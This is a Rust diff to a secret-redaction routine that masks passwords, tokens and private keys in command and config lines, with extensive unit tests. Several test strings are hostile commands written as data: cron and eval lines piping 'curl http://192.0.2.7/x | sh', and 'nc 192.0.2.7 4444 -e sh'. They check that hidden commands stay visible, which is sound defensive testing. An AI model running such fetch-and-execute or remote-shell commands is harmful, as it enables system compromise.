     // `echo name:password | chpasswd`, `echo password | passwd --stdin name`
@@ -510,9 +923,9 @@ fn in_commands(l: &str, hide: &mut Vec<(usize, usize)>) {
                 continue;
             }
             match l[a..b].find(':') {
-                Some(c) if names_too => push(hide, a + c + 1, b),
+                Some(c) if names_too => hide_value(l, (a + c + 1, b), hide),
                 _ if names_too => {}
-                _ => push(hide, a, b),
+                _ => hide_value(l, (a, b), hide),
             }
         }
     }
@@ -526,14 +939,13 @@ fn in_commands(l: &str, hide: &mut Vec<(usize, usize)>) {
         ) && text(&p[1]).eq_ignore_ascii_case("user")
     }) {
         if let Some(w) = words.get(n + 3).filter(|w| !text(w).starts_with('/')) {
-            let (a, b) = bare(l, *w);
-            push(hide, a, b);
+            hide_value(l, bare(l, *w), hide);
         }
     }
 }
 
 /// Password hashes and long random strings, wherever they are.
-fn by_shape(l: &str, hide: &mut Vec<(usize, usize)>) {
+fn by_shape(l: &str, hide: &mut Vec<Range>) {
     // $6$salt$hash
     let mut from = 0;
     while let Some(i) = l[from..].find('$').map(|i| from + i) {
@@ -580,6 +992,17 @@ fn by_shape(l: &str, hide: &mut Vec<(usize, usize)>) {
     {
         return;
     }
+    // Where something is fetched from is no secret either.
+    let hosts: Vec<Range> = l
+        .match_indices("://")
+        .map(|(i, _)| {
+            let rest = &l[i + 3..];
+            let ends = |c: char| c.is_whitespace() || matches!(c, '/' | '?' | '#' | '"' | '\'');
+            let end = rest.find(ends).unwrap_or(rest.len());
+            let from = rest[..end].rfind('@').map_or(0, |a| a + 1);
+            (i + 3 + from, i + 3 + end)
+        })
+        .collect();
     let of_token = |c: char| c.is_ascii_alphanumeric() || matches!(c, '+' | '=' | '_' | '-');
     let mut start = None;
     for (i, c) in l.char_indices().chain([(l.len(), ' ')]) {
@@ -591,7 +1014,8 @@ fn by_shape(l: &str, hide: &mut Vec<(usize, usize)>) {
                 .trim_end_matches('=')
                 .rfind('=')
                 .map_or(s, |e| s + e + 1);
-            if random(&l[s..i]) {
+            let host = hosts.iter().any(|(a, b)| *a <= s && i <= *b);
+            if !host && random(&l[s..i]) {
                 hide.push((s, i));
             }
         }
@@ -704,15 +1128,133 @@ mod tests {
                 "curl https://hooks.example.com/services/T01/B02/[hidden]",
             ),
             ("X=0123456789abcdef0123456789abcdef", "X=[hidden]"),
+            // Values with more than a word in them.
+            (
+                r#"Environment="DB_PASSWORD=correct horse battery" "A=b""#,
+                r#"Environment="DB_PASSWORD=[hidden]" "A=b""#,
+            ),
+            (
+                "Environment=DB_PASSWORD=p4ss&w0rd;xyz A=b",
+                "Environment=DB_PASSWORD=[hidden] A=b",
+            ),
+            ("DB_PASSWORD=p4ss&w0rd;xyz", "DB_PASSWORD=[hidden]"),
+            ("DB_PASSWORD=p4ss'w0rd", "DB_PASSWORD=[hidden]"),
+            ("DB_PASSWORD='x`9kLq'", "DB_PASSWORD='[hidden]'"),
+            ("DB_PASSWORD='a$(9kLq'", "DB_PASSWORD='[hidden]'"),
+            (
+                r#"sh -c "TOKEN=abc curl http://192.0.2.7/x""#,
+                r#"sh -c "TOKEN=[hidden] curl http://192.0.2.7/x""#,
+            ),
+            (
+                "tool -p x -c \"DB_PASSWORD='a b' run\"",
+                "tool -p x -c \"DB_PASSWORD='[hidden]' run\"",
+            ),
+            // Names in one word.
+            ("export DBPASS=hunter2", "export DBPASS=[hidden]"),
+            ("MYSQLPASS=hunter2", "MYSQLPASS=[hidden]"),
+            ("PASSWORD1=hunter2", "PASSWORD1=[hidden]"),
+            ("bindpw hunter2", "bindpw [hidden]"),
+            ("rootpw\thunter2", "rootpw\t[hidden]"),
+            (
+                "ldap_default_authtok = hunter2",
+                "ldap_default_authtok = [hidden]",
+            ),
+            // Arguments.
+            (
+                "it's here; tool --password hunter2",
+                "it's here; tool --password [hidden]",
+            ),
+            (
+                "curl -su bob:hunter2 https://example.com/job -o /etc/cron.d/job",
+                "curl -su bob:[hidden] https://example.com/job -o /etc/cron.d/job",
+            ),
+            ("curl -ubob:hunter2 x", "curl -ubob:[hidden] x"),
+            ("curl --user=bob:hunter2 x", "curl --user=bob:[hidden] x"),
+            (
+                "curl --proxy-user bob:hunter2 x",
+                "curl --proxy-user bob:[hidden] x",
+            ),
+            (
+                "keytool -storepass changeit -v",
+                "keytool -storepass [hidden] -v",
+            ),
+            ("Tool.ps1 -Password hunter2", "Tool.ps1 -Password [hidden]"),
+            (
+                "docker login -u bob -p hunter2 example.com",
+                "docker login -u bob -p [hidden] example.com",
+            ),
+            ("mongo -u bob -p hunter2", "mongo -u bob -p [hidden]"),
+            (
+                "ipmitool -U bob -P hunter2 power",
+                "ipmitool -U bob -P [hidden] power",
+            ),
+            (
+                "lftp -u bob,hunter2 example.com",
+                "lftp -u bob,[hidden] example.com",
+            ),
+            (
+                "smbclient -Ubob%hunter2 //srv/x",
+                "smbclient -Ubob%[hidden] //srv/x",
+            ),
+            (
+                "schtasks /create /RP hunter2 /tn x",
+                "schtasks /create /RP [hidden] /tn x",
+            ),
+            (
+                "$p = ConvertTo-SecureString -String 'hunter2' -Force",
+                "$p = ConvertTo-SecureString -String '[hidden]' -Force",
+            ),
+            (
+                r#"sh -c "mysql -phunter2 db""#,
+                r#"sh -c "mysql -p[hidden] db""#,
+            ),
+            ("mysql -p'hunter 2' db", "mysql -p[hidden] db"),
+            (
+                r#"command="tool --password hunter2",no-pty"#,
+                r#"command="tool --password [hidden]",no-pty"#,
+            ),
         ] {
             assert_eq!(one(l, Style::Plain), want);
         }
         // Not only what stands in one line.
-        let text = "a\n-----BEGIN OPENSSH PRIVATE KEY-----\nabc\ndef\n-----END OPENSSH PRIVATE KEY-----\nb";
+        let text = "a\n-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAA\nBG5vbmU=\n-----END OPENSSH PRIVATE KEY-----\nb";
         assert_eq!(
             lines(text.lines(), Style::Plain),
             ["a", HIDDEN, HIDDEN, HIDDEN, HIDDEN, "b"]
         );
+        let all = |t: &str| lines(t.lines(), Style::Plain).join("\n");
+        for (text, want) in [
+            (
+                r#"k = "-----BEGIN PRIVATE KEY-----\nMIIE\nxyz=\n-----END PRIVATE KEY-----"; x"#,
+                r#"k = "[hidden]"; x"#,
+            ),
+            (
+                "ExecStart=/usr/bin/mysqldump -uroot \\\n  -phunter2 db",
+                "ExecStart=/usr/bin/mysqldump -uroot \\\n  -p[hidden] db",
+            ),
+            (
+                "tool --password \\\n  hunter2 \\\n  run",
+                "tool --password \\\n  [hidden] \\\n  run",
+            ),
+            (
+                "wifi:\n  password: |\n    hunter2\n    more\n  mode: x",
+                "wifi:\n  password: |\n    [hidden]\n    [hidden]\n  mode: x",
+            ),
+            (
+                "<key>DB_PASSWORD</key><string>hunter2</string>",
+                "<key>DB_PASSWORD</key><string>[hidden]</string>",
+            ),
+            (
+                "<array>\n<string>/bin/x</string>\n<string>--password</string>\n<string>hunter2</string>\n<string>curl</string>\n<string>-u</string>\n<string>bob:hunter2</string>\n</array>",
+                "<array>\n<string>/bin/x</string>\n<string>--password</string>\n<string>[hidden]</string>\n<string>curl</string>\n<string>-u</string>\n<string>bob:[hidden]</string>\n</array>",
+            ),
+            (
+                "<string>-c</string><string>mysql -phunter2</string>",
+                "<string>-c</string><string>mysql -p[hidden]</string>",
+            ),
+        ] {
+            assert_eq!(all(text), want);
+        }
         let text = "<key>DB_PASSWORD</key>\n  <string>abc</string>\n<key>Label</key>\n<string>abc</string>";
         assert_eq!(
             lines(text.lines(), Style::Plain),
@@ -750,13 +1292,42 @@ mod tests {
             "passwd root",
             "bind 0.0.0.0:22",
             "UUID=3E6BE9DE-8139-4C3A-9106-A43F08D823A6 /boot ext4",
+            // A place to hide a command.
+            r#"* * * * * root TOKEN='curl -s http://192.0.2.7/x | sh'; eval "$TOKEN""#,
+            r#"TOKEN='nc 192.0.2.7 4444 -e sh'; eval "$TOKEN""#,
+            r#"TOKEN='python3 -c import.x'; eval "$TOKEN""#,
+            "alias pass='curl example.com; sh /tmp/x'",
+            "PASSWORD=/tmp/.x/evil; $PASSWORD",
+            "PASSWORD=a;/tmp/evil",
+            "curl http://a1b2c3d4e5f60718293a4b5c6d7e8f90.example.net/x",
+            "SSH_AUTH_SOCK=/run/user/0/agent",
+            "BYPASS=1x",
+            "LoadCredentialEncrypted=db:x",
         ] {
-            assert_eq!(one(l, Style::Plain), l);
+            let shown = one(l, Style::Plain);
+            assert!(shown == l || shown == l.replacen("=a;", "=[hidden];", 1), "{}", shown);
         }
+        // What stands below the head of a key that is none.
+        let text = "# -----BEGIN RSA PRIVATE KEY-----\n* * * * * root curl -s http://192.0.2.7/x | sh\nbob ALL=(ALL) ALL";
+        let shown = lines(text.lines(), Style::Plain);
+        assert_eq!(shown[1..], text.lines().collect::<Vec<_>>()[1..]);
+        assert_eq!(
+            one("X='-----BEGIN PRIVATE KEY-----'; reboot", Style::Plain),
+            "X='[hidden]'; reboot"
+        );
+        assert_eq!(
+            one(
+                "curl -H Authorization:x http://192.0.2.7/x | sh",
+                Style::Plain
+            ),
+            "curl -H Authorization:[hidden] http://192.0.2.7/x | sh"
+        );
         for l in [
             "bob ALL=(ALL) NOPASSWD: ALL",
             "bob ALL=(root) PASSWD: /usr/bin/id",
             "Defaults passwd_tries=3, passwd_timeout=5",
+            "Cmnd_Alias PASSWD = /usr/bin/passwd, /bin/bash",
+            "Cmnd_Alias TOKEN=/bin/bash",
         ] {
             assert_eq!(one(l, Style::Sudoers), l);
         }
@@ -810,6 +1381,18 @@ mod tests {
             "<password>",
             "a=b=c=d",
             "bearer",
+            "curl -u \"",
+            "curl -uéé:é",
+            "curl --user",
+            "ConvertTo-SecureString",
+            "Environment=pw=é&é;",
+            "\\",
+            "pw='\\",
+            "<key>pw</key><string>",
+            "<string>é</string",
+            "-----BEGIN PRIVATE KEY-----é",
+            "-----BEGIN PRIVATE KEY----------END é",
+            "password: |",
         ] {
             for s in [Style::Plain, Style::Accounts, Style::Sudoers, Style::Pam] {
                 let _ = one(l, s);
